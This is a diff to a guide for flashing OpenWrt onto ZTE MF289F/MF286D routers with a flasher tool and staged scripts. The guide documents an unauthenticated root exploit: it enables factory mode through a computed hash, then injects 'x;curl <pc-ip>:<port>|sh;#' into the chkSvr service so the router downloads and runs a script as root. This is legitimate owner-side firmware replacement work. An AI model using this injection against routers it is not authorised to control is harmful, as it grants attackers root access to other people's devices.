@@ -2,6 +2,8 @@
 
 For an automated end-to-end run with the same checks, use [mf289f-flasher](../flasher/README.md) via either the browser Web UI with `./mf289f-flasher` or the consolidated guided CLI with `./mf289f-flasher wizard`. This guide documents the full underlying procedure and standalone scripts.
 
+The manual commands below document the live-verified MF289F path and therefore use `--profile mf289f`, `zte_mf289f`, and rootfs on mtd17. For MF286D Nordic B14, use the automated flasher with the MF286D selector or `wizard --device mf286d`; it substitutes the dedicated image identity and rootfs-on-mtd9 profile consistently through backup, Stage 1, and Stage 2.
+
 ## 1. Choosing the OpenWrt version
 
 - OpenWrt 25.12.6 on Linux 6.12 with apk: current default in mf289f-flasher and live-tested on MF289F Ver.A(T2). When building custom images with mf289f-flasher, it automatically passes `diff_packages=true` so 25.12's native apk package set resolves cleanly, and enables both wifi-device and wifi-iface in first-boot Wi-Fi defaults.
@@ -67,12 +69,12 @@ Booting OpenWrt initramfs in Stage 1 avoids gluebi completely so OpenWrt's own u
 
 ## 4. Stage 1: boot OpenWrt initramfs via ubi0_0
 
-For serial recovery or stock firmwares that lack the `CHANGE_MODE` / `chkSvr` path (or fail the MTD/Secure Boot checks), use the standard 3.3 V UART and TFTP procedure at [openwrt.org/toh/zte/mf289f](https://openwrt.org/toh/zte/mf289f).
+For serial recovery or stock firmwares that lack the `CHANGE_MODE` / `chkSvr` path (or fail the exact MTD/stock-FIT checks), use the standard 3.3 V UART and TFTP procedure at [openwrt.org/toh/zte/mf289f](https://openwrt.org/toh/zte/mf289f).
 
 ### Prerequisites
 
 - A PC connected to the stock router over LAN or Wi-Fi. The Go app opens root access automatically; an already open root shell is only an advanced alternative.
-- Completed, verified mtd0 to mtd19 backup with Secure Boot confirmed off, meaning 0xd00dfeed appears at offset 0x00 of the stock kernel; see [01-hardware-mtd-and-backup.md](01-hardware-mtd-and-backup.md).
+- Completed, verified mtd0 to mtd19 backup with raw FIT magic 0xd00dfeed at offset 0x00 of the stock kernel; see [01-hardware-mtd-and-backup.md](01-hardware-mtd-and-backup.md).
 - Locally verified openwrt-25.12.6-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb (or 24.10.8 fallback).
 
 ### Automatic stock root access (factory mode + chkSvr)
@@ -80,7 +82,7 @@ For serial recovery or stock firmwares that lack the `CHANGE_MODE` / `chkSvr` pa
 Both `mf289f-flasher` and [scripts/mf289f_root.py](../scripts/mf289f_root.py) implement the two-step unauthenticated local root path discovered in stock ZTE MF289F userland (analyzed offline in Vodafone IT B01 and live-verified on Vodafone DE B08):
 
 1. **Auto-enabling factory mode (`CHANGE_MODE`):** `chkSvr` only listens on TCP 3535 while factory mode (`fac_mode=1`) is active. If TCP 3535 is closed because the router is in normal mode (`fac_mode=0`), the tool reads `wa_inner_version`, `cr_version`, and `RD` from `/goform/goform_get_cmd_process`, computes `AD = md5(md5(wa_inner_version + cr_version) + RD)`, and posts `isTest=false&goformId=CHANGE_MODE&change_mode=1&AD=<AD>` to `/goform/goform_set_cmd_process`. On the MF289F, this runs `mode_change 1` and starts `chkSvr` inside the running OS without rebooting; the tool then waits up to 6 seconds for TCP 3535 to open.
-2. **Non-blocking version read (`0xe6`):** A read-only `0xe6` request to TCP 3535 reads `cr_version`. Vodafone DE "CR_VDFDEMF289FV1.0.0B08" is live-verified; untested builds log a warning and let you decide whether to continue (`mf289f-flasher wizard` prompts for confirmation and the Web UI flags the build as untested), while all MTD, UBI, FIT, and Secure Boot checks remain enforced before any flash write.
+2. **Non-blocking version read (`0xe6`):** A read-only `0xe6` request to TCP 3535 reads `cr_version`. Vodafone DE `CR_VDFDEMF289FV1.0.0B08` and Nordic `Nordic_MF286D_B14` select exact installation profiles; other builds log a warning while all device-profile, MTD, UBI, and stock-FIT checks remain enforced before any flash write.
 3. The 0xd1 handler inserts its message unfiltered into `dd if=/dev/mtd6 of=/var/dump.bin bs=<message> count=1`. The payload starts with invalid `bs=x`, so dd aborts before opening flash or creating a dump file.
 4. The actual payload is `x;curl <pc-ip>:<random-port>|sh;#`. The semicolon runs curl after the failed dd, and `#` comments out the appended `count=1`. Requests are exactly 2049 bytes and responses exactly 1025 bytes. The implementation checks the response opcode, status, and the 80-byte command-buffer limit.
 5. The downloaded temporary script runs the requested command as root and returns combined output with a random exit-status trailer over a short-lived HTTP listener. Binary size, MD5, and SHA-256 are checked. The listener closes afterward, and nothing is installed persistently on the router.
@@ -111,14 +113,14 @@ For Stage 1, the same root transport invokes the normal relay wrapper. It downlo
    ```bash
    # Via mf289f_root.py (or run the inner `sh ...` command directly in an open root shell):
    ./scripts/mf289f_root.py \
-     'sh /tmp/router_stage1_initramfs.sh --preflight --md5 <EXPECTED_MD5> /tmp/openwrt-initramfs.itb'
+     'sh /tmp/router_stage1_initramfs.sh --profile mf289f --preflight --md5 <EXPECTED_MD5> /tmp/openwrt-initramfs.itb'
    ```
    Confirm "PREFLIGHT_OK" before continuing. It checks that mtd9 is "0:ART", mtd10 is "mac", mtd17 is "rootfs" with size 0x01d00000, ubi0_0 is "kernel", ubi0_1 is "ubi_rootfs", `bad_peb_count` is readable (if > 0, it prints a warning while still allowing you to continue as long as free UBI LEBs are sufficient), mtdblock20 is idle, and free UBI LEBs, free /tmp RAM, FIT magic 0xd00dfeed, and exact file MD5 all pass.
 4. Execute Stage 1 to write only ubi0_0 while leaving ubi0_1 and all other MTDs untouched. Redirect output to a local `/tmp` log first so a transient network drop cannot send SIGPIPE to `ubiupdatevol` or the rollback handler:
    ```bash
    # Via mf289f_root.py (SIGPIPE-safe local RAM log):
    ./scripts/mf289f_root.py --timeout 300 \
-     'sh /tmp/router_stage1_initramfs.sh --execute --md5 <EXPECTED_MD5> /tmp/openwrt-initramfs.itb > /tmp/stage1.log 2>&1; rc=$?; cat /tmp/stage1.log; exit $rc'
+     'sh /tmp/router_stage1_initramfs.sh --profile mf289f --execute --md5 <EXPECTED_MD5> /tmp/openwrt-initramfs.itb > /tmp/stage1.log 2>&1; rc=$?; cat /tmp/stage1.log; exit $rc'
    ```
    The script backs up stock ubi0_0 into `/tmp/stock_kernel_backup.bin`, resizes ubi0_0 to fit initramfs at roughly 60 LEBs, writes via ubiupdatevol with up to 3 attempts, and verifies `upd_marker=0`, `corrupted=0`, and exact read-back MD5. If verification fails, it restores `/tmp/stock_kernel_backup.bin` automatically before any reboot.
 5. Only after seeing "STAGE1_VERIFIED_OK", reboot manually:
